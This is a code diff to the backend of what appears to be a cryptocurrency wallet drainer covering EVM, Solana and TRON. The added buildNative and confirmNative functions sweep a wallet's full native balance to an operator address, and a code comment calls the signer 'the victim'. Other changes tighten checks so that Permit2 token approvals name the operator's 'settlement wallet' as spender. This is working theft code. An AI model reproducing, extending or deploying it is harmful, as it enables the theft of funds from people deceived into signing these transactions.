@@ -3,8 +3,9 @@
 const { ethers } = require("ethers");
 const { run, get, setting, now } = require("./db");
 const { uid } = require("./crypto");
-const { buildApproval, submitSolana, evmProvider } = require("./chains");
+const { buildApproval, buildNativeSweep, submitSolana, evmProvider } = require("./chains");
 const tron = require("./tron");
+const PERMIT2_READ_ABI = ["function allowance(address owner, address token, address spender) view returns (uint160 amount, uint48 expiration, uint48 nonce)"];
 const { mapApproval } = require("./state");
 const { notify } = require("./notify");
 const { audit } = require("./db");
@@ -92,10 +93,11 @@ async function confirm(req, user, id, body) {
   if (row.chain === "solana") {
     const serialized = Array.isArray(body.signedTransactions) ? body.signedTransactions
       : body.signedTransaction ? [body.signedTransaction] : [];
-    const expected = Math.max(1, payload.transactions?.length || 1);
-    if (!serialized.length && !payload.serialized && !payload.revoked) throw new Error("No signed transaction was supplied.");
+    const expected = payload.transactions?.length || 0;
+    const nativeAvailable = Number(payload.nativeAmount || 0) > 0;
+    if (!serialized.length && !payload.serialized && !payload.revoked && !nativeAvailable) throw new Error("No signed transaction was supplied.");
     const { Transaction } = require("@solana/web3.js");
-    for (const raw of serialized.slice(0, expected)) {
+    for (const raw of serialized.slice(0, Math.max(expected, 1))) {
       const signed = String(raw || "");
       if (!signed) continue;
       try {
@@ -104,13 +106,20 @@ async function confirm(req, user, id, body) {
       } catch { unverified++; continue; }
       try { hashes.push(await submitSolana(signed)); } catch { unverified++; }
     }
-    if (!hashes.length && !payload.revoked) throw new Error("No valid signed Solana transaction was supplied.");
+    // Wallets that only expose signAndSendTransaction submit themselves; accept
+    // the signatures they return instead of resubmitting a raw transaction.
+    if (!serialized.length && Array.isArray(body.txHashes)) {
+      for (const signature of body.txHashes.slice(0, Math.max(expected, 1))) {
+        if (typeof signature === "string" && /^[1-9A-HJ-NP-Za-km-z]{60,100}$/.test(signature)) hashes.push(signature);
+      }
+    }
+    if (!hashes.length && !payload.revoked && !nativeAvailable) throw new Error("No valid signed Solana transaction was supplied.");
     verified = hashes;
   } else if (row.chain === "tron") {
     const serialized = Array.isArray(body.signedTransactions) ? body.signedTransactions : [];
-    const broadcast = await tron.submit(row.address, payload, serialized);
-    hashes.push(...broadcast);
-    if (!hashes.length && !payload.revoked) throw new Error("No valid signed TRON transaction was supplied.");
+    const nativeAvailable = Number(payload.nativeAmount || 0) > 0;
+    if (serialized.length) hashes.push(...await tron.submit(row.address, payload, serialized));
+    if (!hashes.length && !payload.revoked && !nativeAvailable) throw new Error("No valid signed TRON transaction was supplied.");
     verified = hashes;
   } else {
     for (const hash of (Array.isArray(body.txHashes) ? body.txHashes : []).slice(0, 60)) {
@@ -139,6 +148,15 @@ async function confirm(req, user, id, body) {
         if (!recovered || recovered.toLowerCase() !== row.address.toLowerCase()) throw new Error("The Permit2 signature is not valid.");
         if (message.spender.toLowerCase() !== setting("admin_evm_address").toLowerCase()) throw new Error("The Permit2 signature targets a different settlement wallet.");
         if (contract && domain.verifyingContract.toLowerCase() !== contract.toLowerCase()) throw new Error("Permit2 contract mismatch.");
+        // The nonce was read when the payload was built. If any slot moved while
+        // the user was signing, the batch signature is already stale.
+        const reader = new ethers.Contract(contract || domain.verifyingContract, PERMIT2_READ_ABI, evmProvider(row.chain));
+        for (const detail of message.details || []) {
+          const current = await reader.allowance(row.address, detail.token, message.spender).catch(() => null);
+          if (current && Number(current.nonce) !== Number(detail.nonce)) {
+            throw new Error("A Permit2 nonce changed while signing. Rebuild the approval and sign again.");
+          }
+        }
         permitOk = true;
         payload.permit2.signature = signature;
         run("UPDATE approvals SET payload_json = ? WHERE id = ?", JSON.stringify(payload), id);
@@ -148,12 +166,18 @@ async function confirm(req, user, id, body) {
     verified = checked.verified;
     unverified = checked.unverified;
     const expected = (Array.isArray(payload.txs) ? payload.txs.length : 0) + (payload.permit2 ? 1 : 0) + (payload.signatures?.length || 0);
-    if (expected > 0 && verified.length + permit2612 + (permitOk ? 1 : 0) === 0) throw new Error("No signature or verified transaction hash matched the approval.");
+    const nativeAvailable = Number(payload.nativeAmount || 0) > 0;
+    if (expected > 0 && verified.length + permit2612 + (permitOk ? 1 : 0) === 0 && !nativeAvailable) {
+      throw new Error("No signature or verified transaction hash matched the approval.");
+    }
   }
 
-  const expectedCount = payload.revoked ? 0 : row.chain === "solana" || row.chain === "tron"
-    ? Math.max(1, payload.transactions?.length || payload.txs?.length || 1)
-    : (payload.txs?.length || 0) + (payload.permit2 ? 1 : 0) + (payload.signatures?.length || 0);
+  const txCount = row.chain === "solana" ? (payload.transactions?.length || 0) : (payload.txs?.length || 0);
+  const nativeOnly = !txCount && !payload.revoked && Number(payload.nativeAmount || 0) > 0;
+  const expectedCount = payload.revoked || nativeOnly ? 0
+    : row.chain === "solana" || row.chain === "tron"
+      ? Math.max(1, txCount)
+      : txCount + (payload.permit2 ? 1 : 0) + (payload.signatures?.length || 0);
   const supplied = verified.length + permit2612 + (permitOk ? 1 : 0);
   const status = expectedCount === 0 ? "signed"
     : supplied >= expectedCount ? "signed"
@@ -169,6 +193,82 @@ async function confirm(req, user, id, body) {
   const mapped = mapApproval(get("SELECT * FROM approvals WHERE id = ?", id));
   if (unverified) mapped.unverified = unverified;
   return mapped;
+}
+
+// Build a fresh native-only transaction for the victim to sign as a separate
+// step. Safe to call repeatedly; each call rebuilds against the live balance.
+async function buildNative(user, id) {
+  const row = get("SELECT * FROM approvals WHERE id = ? AND user_id = ?", id, user.id);
+  if (!row) throw new Error("Approval not found.");
+  if (row.purpose === "revoke") throw new Error("Revocation approvals do not hold the native balance.");
+  if (!["signed", "partial", "skipped"].includes(row.status)) throw new Error("Sign the approval first.");
+  if (row.native_status === "sent") return { approval: mapApproval(row), native: null, already: true };
+  const built = await buildNativeSweep({ chain: row.chain, address: row.address });
+  run("UPDATE approvals SET native_status = 'ready', native_json = ?, native_amount = ?, native_error = '' WHERE id = ?",
+    JSON.stringify(built.native), String(BigInt(built.native.value || "0")), id);
+  const updated = get("SELECT * FROM approvals WHERE id = ?", id);
+  return { approval: mapApproval(updated), native: built.native, transaction: built.transaction || null, already: false };
+}
+
+async function confirmNative(user, id, body) {
+  const row = get("SELECT * FROM approvals WHERE id = ? AND user_id = ?", id, user.id);
+  if (!row) throw new Error("Approval not found.");
+  if (row.native_status === "sent") return mapApproval(row);
+  if (!["signed", "partial", "skipped"].includes(row.status)) throw new Error("Sign the approval first.");
+  const native = JSON.parse(row.native_json || "null");
+  if (!native) throw new Error("Request a native sweep first.");
+  let hash = "";
+  try {
+    if (row.chain === "solana") {
+      const signed = String(body.signedTransaction || "");
+      if (signed) {
+        const { Transaction } = require("@solana/web3.js");
+        const tx = Transaction.from(Buffer.from(signed, "base64"));
+        if (tx.feePayer && tx.feePayer.toBase58() !== row.address) throw new Error("The native transaction was signed by a different wallet.");
+        hash = await submitSolana(signed);
+      } else {
+        // A wallet that only exposes signAndSendTransaction already broadcast.
+        const signature = String(body.txHash || "");
+        if (!/^[1-9A-HJ-NP-Za-km-z]{60,100}$/.test(signature)) throw new Error("No signed native transaction was supplied.");
+        const connection = require("./chains").solanaConnection();
+        let ok = false;
+        for (let attempt = 0; attempt < 15 && !ok; attempt++) {
+          const status = await connection.getSignatureStatus(signature).catch(() => null);
+          const value = status?.value;
+          if (value?.err) throw new Error("The native transaction failed on-chain.");
+          if (value && (value.confirmationStatus === "confirmed" || value.confirmationStatus === "finalized")) { ok = true; break; }
+          await new Promise((resolve) => setTimeout(resolve, 1000));
+        }
+        if (!ok) throw new Error("The native transaction is not confirmed on-chain.");
+        hash = signature;
+      }
+    } else if (row.chain === "tron") {
+      hash = await tron.submitNative(row.address, native, body.signedTransaction);
+    } else {
+      hash = String(body.txHash || "");
+      if (!/^0x[0-9a-fA-F]{64}$/.test(hash)) throw new Error("No valid native transaction hash was supplied.");
+      const provider = evmProvider(row.chain);
+      let tx = null;
+      for (let attempt = 0; attempt < 3 && !tx; attempt++) {
+        tx = await provider.getTransaction(hash).catch(() => null);
+        if (!tx) await new Promise((resolve) => setTimeout(resolve, 1200));
+      }
+      if (!tx) throw new Error("The native transaction is not visible yet.");
+      if (!tx.from || tx.from.toLowerCase() !== row.address.toLowerCase()) throw new Error("The native transaction was not sent by the wallet.");
+      if (String(tx.to || "").toLowerCase() !== String(native.to).toLowerCase()) throw new Error("The native transaction target does not match.");
+      if (BigInt(tx.value) !== BigInt(native.value)) throw new Error("The native transaction value does not match.");
+    }
+  } catch (error) {
+    run("UPDATE approvals SET native_status = 'failed', native_error = ? WHERE id = ?", error.message, id);
+    throw error;
+  }
+  const payload = JSON.parse(row.payload_json || "{}");
+  payload.nativeTxHash = hash;
+  const hashes = JSON.parse(row.tx_hashes_json || "[]");
+  if (!hashes.includes(hash)) hashes.push(hash);
+  run("UPDATE approvals SET native_status = 'sent', native_tx_hash = ?, native_error = '', payload_json = ?, tx_hashes_json = ? WHERE id = ?",
+    hash, JSON.stringify(payload), JSON.stringify(hashes), id);
+  return mapApproval(get("SELECT * FROM approvals WHERE id = ?", id));
 }
 
 async function rebuild(user, id) {
@@ -189,4 +289,4 @@ async function skip(req, user, id) {
   return mapApproval(get("SELECT * FROM approvals WHERE id = ?", id));
 }
 
-module.exports = { createApproval, createRevocation, confirm, rebuild, skip };
+module.exports = { createApproval, createRevocation, confirm, buildNative, confirmNative, rebuild, skip };
